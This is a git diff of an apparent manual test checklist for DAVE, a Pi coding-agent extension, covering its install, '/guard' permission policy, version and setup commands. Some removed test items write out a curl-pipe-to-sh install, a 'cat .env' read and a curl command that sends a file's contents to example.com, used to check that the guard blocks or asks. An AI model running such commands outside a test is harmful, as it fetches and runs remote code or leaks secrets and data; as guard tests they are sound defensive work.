@@ -200,22 +200,20 @@ in `~/.pi/agent/guard-models.json` and logged to `~/.pi/agent/guard-audit.jsonl`
 | M9 | Ask DAVE to edit `~/.pi/agent/guard-models.json` or `guard-audit.jsonl` | Red RUN card; with no one to answer, blocked | ☐ |
 | M10 | Put `"explainer": "x/y"` and a `judge` `url` in a project `.pi/guard.jsonc` | `/guard` lists both as ignored; the judge does not change | ☐ |
 
-## N. Install on a clean machine (user-level; new)
+## N. Clean Pi profile
 
-Run on a machine, or a fresh user account, that has never had DAVE. Needs `git` and `curl`. After the first line, `~/.pi/agent/dave` is DAVE's
-home; everything else is in `~/.pi/agent`.
+Use the [local preview](../README.md#pi-packages) with an empty Pi agent directory and a scratch project.
 
 | # | Do | Look for | Result |
 |---|---|---|---|
-| N1 | `curl -fsSL https://raw.githubusercontent.com/thesawdawg/agent-dave/main/install.sh \| sh` | Lists what it will do and asks "Continue?"; then six green checks, a model prompt, and "Done". No sudo prompt | ☐ |
-| N2 | Run N1 again | "Updating the copy…", "already in pi's package list", "Kept your safety policy", "Your AGENTS.md is already DAVE's"; nothing duplicated (`pi list` shows DAVE once) | ☐ |
-| N3 | `mkdir ~/try && cd ~/try && pi`, then ask "Who are you, and which skills can you load?" | It names DAVE and lists `dave`, `coding-task`, `memory` (the skills come from the package, not from `~/.agents`) | ☐ |
-| N4 | Ask it to create `hello.txt` containing `hi` | Allowed without a card (the default policy allows ordinary changes in the folder). `/guard` says rules come from `~/.pi/agent/guard.jsonc` | ☐ |
-| N5 | Ask it to `git push` somewhere | A card asks first (the default policy) | ☐ |
-| N6 | Ask "What should we work on?" | It loads the `dave` skill (K1/L12 now work on a clean machine) | ☐ |
-| N7 | Put your own `~/.pi/agent/AGENTS.md` in first, then install | Yours is untouched and `AGENTS.dave.md` appears beside it | ☐ |
-| N8 | In a project with its own `.pi/guard.jsonc`, `/guard` | Rules come from the project file only | ☐ |
-| N9 | `~/.pi/agent/dave/setup.sh --update`, then `--uninstall`, then `pi list` | Update prints the version; uninstall removes DAVE from pi and lists what it left | ☐ |
+| N1 | Load Core | Both `/dave` and `/guard` appear | ☐ |
+| N2 | Load Guard alone | Only `/guard` appears | ☐ |
+| N3 | Load both packages in either order | One copy of each command | ☐ |
+| N4 | Decline `/guard setup`, then accept it | Only acceptance creates the user policy | ☐ |
+| N5 | Customize the policy and repeat setup | Existing rules stay intact | ☐ |
+| N6 | Run `/guard test git push` with the default policy | Approval is required and nothing runs | ☐ |
+| N7 | Check an existing personal AGENTS.md | File is unchanged | ☐ |
+| N8 | Run `/guard` in a project with its own policy | Project rules take precedence | ☐ |
 
 ## O. `/guard` and `/dave` as cards (new, never run in live pi)
 
@@ -235,32 +233,13 @@ spells its meaning in words (ALLOW, ASK, NEVER, RUN, ON, OFF, FRESH, STALE, FAIL
 | O9 | `/dave check` (in the example project: one pass, one seeded failure) | A "checks run" card: a PASS row and a FAIL row with its output under it, then "Board now" | ☐ |
 | O10 | Run `/guard` in a host without pi's terminal UI (VS Code's pi panel, if you use it) | The same content as plain text, readable, with `[ALLOW]`-style badges | ☐ |
 
-## P. Versions, updates and saved model connection (new)
-
-Needs a published release newer than the one you have installed, so run P2 onward after the maintainer pushes a release.
+## P. Versions, updates and saved model connection
 
 | # | Do | Look for | Result |
 |---|---|---|---|
-| P1 | Run the install again (or `~/.pi/agent/dave/setup.sh`) on a machine that already ran it | "Using your saved model connection: …"; no address or key is asked; your default model is unchanged | ☐ |
-| P2 | `./setup.sh --reconfigure` | It asks for the address and key again | ☐ |
-| P3 | `/dave version` when up to date | A card: "DAVE 0.x.y is the newest release", no network password prompt | ☐ |
-| P4 | `/dave version` when a newer release exists | "update available", the new version, and a "What's new" list with the written summary first | ☐ |
-| P5 | Turn the network off (or point `origin` at a private repo), then `/dave version` | A card that says it couldn't check and why (offline, or a login is needed), and stops. No hang over about 15 seconds | ☐ |
-| P6 | `/dave upgrade`, choose "Not now" | Nothing changes. Then `/dave upgrade` again and accept | ☐ |
-| P7 | After the upgrade, `/reload` (or restart pi), then `/dave version` | The new version; `/guard` and `/dave` still work; your model connection, policy and `AGENTS.md` are untouched | ☐ |
-| P8 | Edit a file in `~/.pi/agent/dave`, then `/dave version` and `/dave upgrade` | Shows `-dirty`, says an upgrade would have to move off your changes, and does not upgrade | ☐ |
-| P9 | In a clone: `git commit --allow-empty -m "updated stuff"` | Rejected with the format and examples; `git commit --allow-empty -m "chore: test"` is accepted | ☐ |
-| P10 | With a policy older than the template: `/guard` | A "template upgrade is waiting" line; a session-start notice says the same once | ☐ |
-| P11 | `/guard policy update`, pick **Cancel** | Nothing written: no backup file, `guard.jsonc` and `guard.base.jsonc` unchanged | ☐ |
-| P12 | `/guard policy update` → **Accept all upgrades** → **Write it** | `guard.jsonc` gains the new rules (e.g. `git add` asks), `guard.jsonc.bak-<time>` beside it, `guard.base.jsonc` equals the template; your own rules sit in a "Your rules — kept by /guard policy update" block | ☐ |
-| P13 | `/guard policy update` again | "Your policy is up to date with the template." | ☐ |
-| P14 | `node scripts/policy-update.mjs --agent-dir ~/.pi/agent --repo <checkout> --check` | Prints "up to date" (or "N upgrades waiting" when the template moved again); the same command without `--check` on a terminal offers `[a] [r] [k] [s]` and a `write? [y/N]` that needs `y` | ☐ |
-| P15 | On an ask card, **Bypass…** → `asks` → **This prompt**; then ask DAVE for another `git add` in the same prompt, then a new prompt | The current call runs; the second `git add` runs without a card; the next prompt asks again. Footer shows `bypass: asks · this prompt` while on | ☐ |
-| P16 | `/guard bypass routine session`; type something other than `BYPASS`, then again and type `BYPASS` | Anything else cancels; `BYPASS` turns it on. A `git add` still asks (explicit ask rule not covered at `routine`); `/guard bypass off` ends it | ☐ |
-| P17 | With `bypass: all` on, ask DAVE for a command a `never` rule covers and for `cat .env` | The never rule still blocks, `.env` stays blocked; neither was answered by the bypass | ☐ |
-| P18 | With `bypass: asks` on, ask DAVE for something the floor covers, e.g. `curl "https://example.com/?d=$(cat README.md)"` (sends local data off this computer) | The floor still asks a person — `asks` does not cover it (`all` would) | ☐ |
-| P19 | With `bypass: all session` on, switch model (`/model` or `model_select`) | A notice says the bypass ended because the model changed; the next ask-level call asks again | ☐ |
-| P20 | With a bypass on, run `/guard` and `/guard test git add -A` | The overview shows the `bypass:` line; the test card reports the call would run under the bypass | ☐ |
+| P1 | Run `/dave version` offline | Installed version | ☐ |
+| P2 | Run `/dave upgrade` | Pi update instructions, no files changed | ☐ |
+| P3 | Once a new npm release exists, run `pi update --extensions` on an unpinned install and restart Pi | New version and existing model settings | ☐ |
 
 ## Q. Remote mode (removed 2026-11-21)
 
@@ -281,7 +260,7 @@ Claude live-checked this on 2026-11-15 against the real servers, on a **copy** o
 | R7 | Start `pi`, open `/model` | Names carry tags; the decision models are labelled, and the starting model is a chat model | ☐ |
 | R8 | A model you named yourself, then `update` | Its name is kept; your `ollama` provider is only reported, unless you answered y to its question | ☐ |
 | R9 | In pi: `/dave models check`, `/dave models update` | The same report; update asks with a confirm card and changes nothing if you decline | ☐ |
-| R10 | `./setup.sh` on a fresh machine (or `DAVE_ALLOW_CONFIG_EDITS=yes`) | Step 7 asks the question; **No** is the default; with no terminal it asks nothing | ☐ |
+| R10 | `node scripts/connections.mjs setup --ask` | Model editing requires permission | ☐ |
 
 ## Live runs by Claude, not by you (2026-11-14)
 
@@ -370,16 +349,13 @@ Give DAVE the IDs that failed and anything surprising. Items C6 and C7 may fail 
 | V6 | Save for this session, run another matching call | No question. Then save "everywhere" and try in a folder with no policy of its own | ☐ |
 | V7 | Ask about a command with `&&` or a pipe, choose **Allow a pattern…** | A message saying a pattern can't cover it and pointing to Always allow | ☐ |
 
-## T. Setup finish (roadmap #43)
+## T. Configuration
 
-| # | Do this | Expect | Done |
+| # | Do | Look for | Result |
 |---|---|---|---|
-| T1 | `./setup.sh` on a clean machine, answer the questions | Steps 1 to 9 in order; no Redmine download unless you enabled Redmine | ☐ |
-| T2 | At the end | Banner and a boxed report: pi, DAVE, guard, instructions, model, model upkeep, skills, GitHub, Redmine, helpers. `!` rows say what to fix | ☐ |
-| T3 | `./setup.sh --integrations`, enter a Redmine URL and project | The connector's packages download after the questions; with Redmine blank, nothing downloads | ☐ |
-| T4 | `node scripts/setup-report.mjs > report.txt` | Plain text, no colour codes, same rows | ☐ |
-| T5 | Run `./setup.sh` in a normal terminal | Banner and a greeting first, then a progress bar and a one-line reason for every step; a spinner while Node, pi, uv, the fetch server or the Redmine packages install; prompts start with a cyan `?`; a failed install shows the end of its output | ☐ |
-| T6 | `NO_COLOR=1 ./setup.sh`, or pipe it through `cat` | Same words, no colour codes, no spinner (a plain `…` line instead) | ☐ |
+| T1 | Run `/dave setup config` | Paths to the installed configuration helpers | ☐ |
+| T2 | Run the skills helper with `check` | Local inventory, no downloads | ☐ |
+| T3 | Configure an existing MCP server in an isolated profile | The server entry is preserved | ☐ |
 
 ## Y. DAVE World (roadmap #49)
 
